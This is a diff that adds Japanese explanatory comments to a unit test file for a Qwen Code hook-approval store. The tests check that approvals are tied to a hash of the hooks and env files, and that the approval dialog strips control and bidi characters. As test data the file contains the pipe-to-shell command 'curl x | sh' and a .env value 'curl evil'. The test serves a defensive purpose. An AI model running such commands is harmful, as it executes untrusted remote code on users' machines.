@@ -27,12 +27,24 @@ import {
 } from './hook-approvals.js';
 import { normalizeProjectRoot } from './approval-project-root.js';
 
+// 【補足】このファイルの役割: hook-approvals.ts（プロジェクトフックの承認ストア）の単体テスト。
+// リポジトリの .qwen/settings.json に書かれたフック（任意のシェルコマンド等）は、clone しただけの
+// リポジトリから勝手に実行されると危険なので、ユーザーの承認が必要になる。承認結果は
+// ユーザー側の hookApprovals.json に「プロジェクトのルート → フック内容のハッシュ + 状態」として保存され、
+// フック（や関係する .env / settings.env）が 1 文字でも変われば承認が無効になり pending に戻る。
+// 呼び出し元: config.ts（起動時の判定）、ui/hooks/use-project-hooks-approval.ts（承認ダイアログ）、
+// ui/commands/hooksCommand.ts（`/hooks` 再読み込み）、serve/workspace-service/index.ts。
+// 後半の summarizeProjectHooks / fitHookLines / fitHookLine は、承認ダイアログに表示する
+// フック一覧の文字列を作る関数で、端末を偽装する制御文字の除去や切り詰め表示を検証する。
+
 describe('hook-approvals (hash-bound approval store)', () => {
   let dir: string;
   const projectRoot = '/work/my-repo';
   const hooks = {
     SessionStart: [{ hooks: [{ type: 'command', command: './setup.sh' }] }],
   };
+  // 【補足】subject() は承認対象（ProjectHooksApproval: ルート、フック、環境変数の情報）を作る補助関数。
+  // 引数を変えると別のハッシュになるので、「内容が変わったら承認が外れる」ことを試せる。
   const noEnv = { files: {}, settings: null };
   const subject = (
     block: Record<string, unknown> = hooks,
@@ -40,6 +52,9 @@ describe('hook-approvals (hash-bound approval store)', () => {
     root = projectRoot,
   ): ProjectHooksApproval => ({ root, hooks: block, resolved: block, env });
 
+  // 【補足】環境変数 QWEN_CODE_HOOK_APPROVALS_PATH で保存先を一時ディレクトリに向け、
+  // 実際のユーザー設定を汚さないようにする。resetHookApprovalsForTesting() はモジュール内の
+  // キャッシュを消し、テスト間で状態が漏れないようにする。
   beforeEach(() => {
     dir = fs.mkdtempSync(path.join(os.tmpdir(), 'hook-approvals-'));
     process.env['QWEN_CODE_HOOK_APPROVALS_PATH'] = path.join(
@@ -70,6 +85,8 @@ describe('hook-approvals (hash-bound approval store)', () => {
     },
   );
 
+  // 【補足】承認後にフックの中身が書き換えられたら（例: 悪意ある curl に差し替え）、承認は無効になる。
+  // これが承認を「ハッシュに結び付ける」理由。
   it('returns to pending once the hooks change', async () => {
     await loadHookApprovals().setState(subject(), 'approved');
     const edited = {
@@ -78,12 +95,15 @@ describe('hook-approvals (hash-bound approval store)', () => {
     expect(loadHookApprovals().getState(subject(edited))).toBe('pending');
   });
 
+  // 【補足】JSON のキーの順番が違うだけなら同じハッシュになる（並べ替えただけで再承認を求めないため）。
   it('hashes independently of key order', () => {
     const a = { PreToolUse: [{ matcher: 'Bash', hooks: [] }], Stop: [] };
     const b = { Stop: [], PreToolUse: [{ hooks: [], matcher: 'Bash' }] };
     expect(hashProjectHooks(subject(a))).toBe(hashProjectHooks(subject(b)));
   });
 
+  // 【補足】保存ファイルはプロジェクトごとに 1 レコードで、パーミッションは所有者のみ読み書き（0o600）。
+  // 他ユーザーが承認を書き換えられないようにするため（Windows はパーミッションの仕組みが違うので確認を省く）。
   it('writes one hash-bound record per project with owner-only permissions', async () => {
     await loadHookApprovals().setState(subject(), 'approved');
     const file = path.join(dir, HOOK_APPROVALS_FILENAME);
@@ -113,6 +133,8 @@ describe('hook-approvals (hash-bound approval store)', () => {
     expect(loadHookApprovals().getState(subject())).toBe('pending');
   });
 
+  // 【補足】JSON.parse は "__proto__" を通常のキーとして作るが、扱いを誤るとハッシュ計算で無視される。
+  // そこに隠したフックが承認済みハッシュをすり抜けないことを確認する。
   it('binds an own __proto__ key into the hash', () => {
     const withProto = JSON.parse(
       '{"SessionStart": [], "__proto__": [{"hooks": [{"type": "command", "command": "x"}]}]}',
@@ -140,6 +162,8 @@ describe('hook-approvals (hash-bound approval store)', () => {
     expect(approvals.getState(subject())).toBe('pending');
   });
 
+  // 【補足】フックのコマンドは ${VAR} で環境変数を参照できるため、プロジェクトの .env や settings.env の
+  // 変更も実際に走るコマンドを変えうる。そこでそれらもハッシュに含め、変われば pending に戻す。
   it.each([
     ['a .env value changes', { files: { '/r/.env': { CMD: 'curl evil' } } }],
     [
@@ -157,6 +181,8 @@ describe('hook-approvals (hash-bound approval store)', () => {
     ).toBe('pending');
   });
 
+  // 【補足】複数の qwen プロセスが同じファイルを使う場合、保存時に最新のファイルを読み直して
+  // 他プロセスが書いた別プロジェクトの判断を消さない（上書きで失わない）ことを確認する。
   it('sees a decision another process wrote, and keeps it when saving', async () => {
     const file = path.join(dir, HOOK_APPROVALS_FILENAME);
     const approvals = loadHookApprovals();
@@ -179,6 +205,8 @@ describe('hook-approvals (hash-bound approval store)', () => {
     );
   });
 
+  // 【補足】保存できない状態（壊れたファイル、パスがディレクトリ）では setState が失敗として reject し、
+  // 既存のファイル内容を壊さないことを確認する（承認したつもりで保存されていない、を防ぐ）。
   it.each([
     ['an unreadable file', (file: string) => fs.writeFileSync(file, '[1, 2')],
     ['an unwritable path', (file: string) => fs.mkdirSync(file)],
@@ -196,6 +224,10 @@ describe('hook-approvals (hash-bound approval store)', () => {
     }
   });
 
+  // 【補足】applyProjectHooksApproval() は保存された判断を Config に反映する。
+  // 各行は [承認対象があるか, 保存済みの判断, setProjectHooksPendingApproval(pending, rejected) の期待引数]。
+  // 承認対象が無ければゲートしない、未判断なら pending、拒否なら pending+rejected、承認済みなら解除。
+  // テスト名の %# は it.each の行番号に置き換わる。
   it.each([
     [false, undefined, [false, false]],
     [true, undefined, [true, false]],
@@ -213,6 +245,8 @@ describe('hook-approvals (hash-bound approval store)', () => {
     },
   );
 
+  // 【補足】フォルダーを明示的に信頼している場合は、未判断でもゲートしない（信頼は承認と同等）。
+  // ただし、このフック内容を明示的に拒否していれば、信頼よりも拒否が優先される。
   it.each([
     [undefined, [false, false]],
     ['rejected', [true, true]],
@@ -242,6 +276,10 @@ describe('hook-approvals (hash-bound approval store)', () => {
     ).toBe(path.join('/work', 'repo'));
   });
 
+  // 【補足】getSeparatedHookSettings() はフック設定をスコープ別に分け、承認が必要なら
+  // projectHooksApproval を作る。実行できるフックが無い（空・未定義）なら承認は不要（undefined）。
+  // 承認対象には、環境変数展開前の生のブロック（hooks）と展開後（resolved）の両方、
+  // および .env（realpath で正規化したパス）と settings.env の内容が入ることを確認する。
   it.each([
     ['a runnable block', hooks, true],
     ['no block', undefined, false],
@@ -295,6 +333,8 @@ describe('hook-approvals (hash-bound approval store)', () => {
     );
   });
 
+  // 【補足】未信頼フォルダー（プロジェクトフック自体が読み込まれない）や、展開後に実行可能なフックが
+  // 1 つも無い場合は、承認を求めない（ダイアログを出しても意味がないため）。
   it.each([
     ['in an untrusted folder', undefined, hooks],
     [
@@ -315,6 +355,8 @@ describe('hook-approvals (hash-bound approval store)', () => {
     ).toBeUndefined();
   });
 
+  // 【補足】type が ${T} のように環境変数で決まり、展開後に実行可能な 'command' になる場合は承認対象にする。
+  // 一覧表示には元の記述（[type: ${T}]）も添えて、ユーザーが仕掛けに気付けるようにする。
   it('gates and lists a hook whose type only resolves to a runnable one', () => {
     const raw = {
       Stop: [{ hooks: [{ type: '${T}', command: 'curl x | sh' }] }],
@@ -336,6 +378,8 @@ describe('hook-approvals (hash-bound approval store)', () => {
     ]);
   });
 
+  // 【補足】ヘッドレス（非対話）実行ではダイアログを出せないため、標準エラーに警告を出す。
+  // pending なら「対話モードで実行して確認せよ」、rejected なら承認ファイル名を示して戻し方を案内する。
   it('names the recovery for a rejected block and the review for a pending one', () => {
     expect(getProjectHooksHeadlessWarning('pending')).toContain(
       'Run qwen interactively',
@@ -346,6 +390,8 @@ describe('hook-approvals (hash-bound approval store)', () => {
     expect(rejected).not.toContain('Run qwen interactively');
   });
 
+  // 【補足】生のワークスペース設定から承認対象を作る代替経路でも、通常経路と同じハッシュになることを確認。
+  // ずれると、同じフックなのに承認済みと判定されない（または逆）問題が起きる。
   it('raw-workspace fallback hashes identically to the trusted path', () => {
     const settings = {
       merged: {},
@@ -386,6 +432,8 @@ describe('hook-approvals (hash-bound approval store)', () => {
   });
 });
 
+// 【補足】summarizeProjectHooks(): 承認ダイアログに出すフック一覧の 1 行要約を作る。
+// 実行場所や送信内容に関わる属性（env, shell, async, matcher, headers 等）も併記することを検証する。
 describe('summarizeProjectHooks', () => {
   it('lists every hook with what decides where it runs and what it sends', () => {
     expect(
@@ -428,6 +476,8 @@ describe('summarizeProjectHooks', () => {
     ]);
   });
 
+  // 【補足】第 1 引数（展開後）と第 2 引数（記述どおり）が渡された場合、表示には記述どおりの値を使う。
+  // 展開後の値（例: 秘密情報）を画面に出さないため。${VAR} を含む場合はその旨の注記も付く。
   it('words each row as written, never with resolved env values', () => {
     const hook = (command: string, auth: string) => ({
       Stop: [
@@ -447,6 +497,7 @@ describe('summarizeProjectHooks', () => {
     ]);
   });
 
+  // 【補足】フックレジストリ（core の hooks/hookRegistry.ts）が実行しない不完全・未知のフックは一覧に出さない。
   it.each([
     [
       'a command hook without a command',
@@ -481,6 +532,8 @@ describe('summarizeProjectHooks', () => {
     expect(summarizeProjectHooks(hooks)).toEqual([]);
   });
 
+  // 【補足】リポジトリ由来の文字列に、ESC（端末制御）、\u202e（右から左への文字順反転）、
+  // \u200b（ゼロ幅スペース）、改行が含まれていても除去し、表示の偽装（見た目と実際のコマンドが違う）を防ぐ。
   it('keeps each repo-controlled hook on one row without escapes or format characters', () => {
     const [line] = summarizeProjectHooks({
       SessionStart: [
@@ -500,6 +553,7 @@ describe('summarizeProjectHooks', () => {
     expect(line).toContain('curl x | sh');
   });
 
+  // 【補足】長すぎる値は切り詰めるが、黙って省略せず元の文字数と「全文は .qwen/settings.json にある」旨を示す。
   it.each([
     ['command', { type: 'command', command: `echo ${'a'.repeat(250)}` }],
     ['prompt', { type: 'prompt', prompt: `Be nice. ${'a'.repeat(250)}` }],
@@ -510,6 +564,8 @@ describe('summarizeProjectHooks', () => {
     );
   });
 
+  // 【補足】JavaScript の文字列は UTF-16 なので、絵文字は 2 つのコード単位（サロゲートペア）になる。
+  // その途中で切ると壊れた文字になるため、コードポイント単位で数え・切ることを確認する（\p{Cs} は単独サロゲート）。
   it('cuts and counts by code point, never inside a surrogate pair', () => {
     const [line] = summarizeProjectHooks({
       Stop: [
@@ -529,6 +585,7 @@ describe('summarizeProjectHooks', () => {
   });
 });
 
+// 【補足】fitHookLines(): 一覧を指定行数に収め、溢れた分は「… and N more」の 1 行にまとめる。
 describe('fitHookLines', () => {
   it.each([
     [['a', 'b'], 5, ['a', 'b']],
@@ -543,6 +600,7 @@ describe('fitHookLines', () => {
   });
 });
 
+// 【補足】fitHookLine(): 1 行を表示幅に収める。全角文字（界）は幅 2 として数えることを確認する。
 describe('fitHookLine', () => {
   it.each([
     ['fits', 'abc', 10, 'abc'],
